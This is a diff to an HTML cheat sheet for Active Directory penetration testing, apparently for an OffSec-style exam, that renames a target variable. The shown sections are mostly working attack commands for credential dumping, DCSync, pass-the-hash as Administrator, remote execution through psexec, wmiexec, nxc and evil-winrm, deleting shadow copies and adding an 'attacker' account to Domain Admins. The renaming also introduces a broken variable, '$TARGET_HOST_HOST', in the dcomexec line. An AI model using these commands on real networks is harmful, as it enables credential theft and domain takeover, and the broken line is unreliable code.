@@ -96,12 +96,12 @@ Neither proven?
   → enumerate admin rights / ACLs / sessions / groups / delegation / services
 </code></pre>
 <h3>Member-host admin path</h3>
-<pre class="ref-code"><code class="language-bash"># $TARGET = the member host you proved admin on (its IP or FQDN — define it
+<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = the member host you proved admin on (its IP or FQDN — define it
 # here; it is NOT defined anywhere else in this file):
-export TARGET='<member-host-ip-or-fqdn>'
+export TARGET_HOST='<member-host-ip-or-fqdn>'
 # Prove admin capability separately first.
-impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET"
-impacket-secretsdump -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET_HOST"
+impacket-secretsdump -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET_HOST"
 </code></pre>
 <h3>DCSync / replication-rights path</h3>
 <pre class="ref-code"><code class="language-bash"># Only after replication rights are proven; start with the account you need.
@@ -166,11 +166,11 @@ set up pivot if needed
 REPEAT ENUMERATION WITH EVERY NEW IDENTITY
 </code></pre>
 <p>Quick commands — the SMB/LDAP lines are already in 9.0A §2; they are not repeated here. SYSVOL/scripts/descriptions: <code>smbclient //$DC_IP/SYSVOL -U $DOMAIN/$AUTH_USER -c 'recurse; ls'</code> and <code>bloodyAD -H $DC -i $DC_IP -d $DOMAIN -u $AUTH_USER -p $AUTH_PASS get object &lt;user&gt; --attr description</code>. Only the WinRM validation is new:</p>
-<pre class="ref-code"><code class="language-bash"># $TARGET = one justified WinRM host (IP or FQDN — the host you will actually
+<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = one justified WinRM host (IP or FQDN — the host you will actually
 # log on to, not the DC by default):
-export TARGET='<winrm-host-ip-or-fqdn>'
+export TARGET_HOST='<winrm-host-ip-or-fqdn>'
 # Validate one justified WinRM host first; expand only from observed reachability / Credential Debt.
-nxc winrm "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+nxc winrm "$TARGET_HOST" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
 </code></pre>
 <p><strong>BloodHound rule:</strong> do not look only for "shortest path to Domain Admin". Inspect the current user's <strong>outgoing object control</strong>, group membership, writable objects, delegation relationships, session/admin relationships and certificate-related paths. Re-run/re-interpret the graph whenever you obtain a new identity.</p>
 <p><strong>Pivot rule:</strong> OffSec confirms that pivoting may be required in the AD set. Re-enumerate routes and reachable services after each foothold.</p>
@@ -1090,9 +1090,9 @@ net group "Domain Admins" attacker /add /domain  # only if the edge plan verifie
 <summary>9.10 Lateral Movement in AD</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when a credential or hash is proven on one host and you need the next host.</p><p><b>Needs:</b> valid material, reachable service (SMB, WinRM, RDP, LDAP), and local admin proof.</p><p><b>Expected output:</b> Look for a shell or session on the next host with identity confirmed by whoami.</p><p><b>If it fails:</b> If it fails, distinguish auth success from admin rights; Pwn3d! matters, not just logon.</p></div>
 <p><code>[AD:LATERAL]</code></p>
-<pre class="ref-code"><code class="language-bash"># $TARGET = one justified host per line (IP/FQDN) — $IP was undefined in this
-# file, so every line below uses $TARGET. Define it before running a line:
-#   export TARGET='<target-host>'
+<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = one justified host per line (IP/FQDN) — $IP was undefined in this
+# file, so every line below uses $TARGET_HOST. Define it before running a line:
+#   export TARGET_HOST='<target-host>'
 # ── REMOTE CODE EXECUTION (choose based on what's open) ──
 # WinRM (5985): evil-winrm
 # SMB (445): psexec, smbexec, atexec
@@ -1102,21 +1102,21 @@ net group "Domain Admins" attacker /add /domain  # only if the edge plan verifie
 # RDP (3389): xfreerdp
 
 # ── IMPACKET SUITE ──
-impacket-psexec $DOMAIN/user@$TARGET               # Creates service, uploads binary
-impacket-psexec $DOMAIN/user@$TARGET -hashes :NTLMHASH
-impacket-wmiexec $DOMAIN/user@$TARGET              # WMI — no service created
-impacket-smbexec $DOMAIN/user@$TARGET              # SMB — no binary on disk
-impacket-atexec $DOMAIN/user@$TARGET "whoami"      # Task scheduler
-impacket-dcomexec $DOMAIN/$AUTH_USER@$TARGET_HOST 'cmd.exe /c whoami' -object MMC20  # DCOM
+impacket-psexec $DOMAIN/user@$TARGET_HOST               # Creates service, uploads binary
+impacket-psexec $DOMAIN/user@$TARGET_HOST -hashes :NTLMHASH
+impacket-wmiexec $DOMAIN/user@$TARGET_HOST              # WMI — no service created
+impacket-smbexec $DOMAIN/user@$TARGET_HOST              # SMB — no binary on disk
+impacket-atexec $DOMAIN/user@$TARGET_HOST "whoami"      # Task scheduler
+impacket-dcomexec $DOMAIN/$AUTH_USER@$TARGET_HOST_HOST 'cmd.exe /c whoami' -object MMC20  # DCOM
 
 # ── nxc ──
-nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'           # cmd
-nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'      # PowerShell
-nxc winrm $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
-nxc smb $TARGET -u admin -H HASH  # Validate one justified host first; use Credential Debt for any expansion
+nxc smb $TARGET_HOST -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'           # cmd
+nxc smb $TARGET_HOST -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'      # PowerShell
+nxc winrm $TARGET_HOST -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
+nxc smb $TARGET_HOST -u admin -H HASH  # Validate one justified host first; use Credential Debt for any expansion
 
 # ── EVIL-WINRM ──
-evil-winrm -i $TARGET -u "$AUTH_USER" -p "$AUTH_PASS"
+evil-winrm -i $TARGET_HOST -u "$AUTH_USER" -p "$AUTH_PASS"
 # Upload tool:
 upload /tmp/winPEAS.exe
 # Capture the flag in place from this interactive target shell:
@@ -1162,19 +1162,19 @@ vssadmin delete shadows /for=C: /quiet
 impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
 
 # ── PASS-THE-HASH DA ──
-# $TARGET = one justified host (the host you are validating against — $IP was
+# $TARGET_HOST = one justified host (the host you are validating against — $IP was
 # undefined in this file; define the target before running these):
-export TARGET='<target-ip>'
-impacket-psexec $DOMAIN/Administrator@$TARGET -hashes :NTLMHASH
-impacket-wmiexec $DOMAIN/Administrator@$TARGET -hashes :NTLMHASH
-evil-winrm -i $TARGET -u Administrator -H NTLMHASH
-nxc smb $TARGET -u Administrator -H NTLMHASH -x 'whoami'
+export TARGET_HOST='<target-ip>'
+impacket-psexec $DOMAIN/Administrator@$TARGET_HOST -hashes :NTLMHASH
+impacket-wmiexec $DOMAIN/Administrator@$TARGET_HOST -hashes :NTLMHASH
+evil-winrm -i $TARGET_HOST -u Administrator -H NTLMHASH
+nxc smb $TARGET_HOST -u Administrator -H NTLMHASH -x 'whoami'
 
 # ── VALIDATE DA HASH ON ONE JUSTIFIED HOST FIRST ──
 # Start with a host already shown reachable/relevant; record auth vs admin separately.
-nxc smb $TARGET -u Administrator -H NTLMHASH
+nxc smb $TARGET_HOST -u Administrator -H NTLMHASH
 # Only when provenance proves this is a local/SAM credential on that exact host:
-nxc smb $TARGET -u Administrator -H NTLMHASH --local-auth
+nxc smb $TARGET_HOST -u Administrator -H NTLMHASH --local-auth
 # Expand only through observed in-scope services / Credential Debt; do not blanket-spray a /24.
 
 # ── DUMP LSASS (for more creds) ──
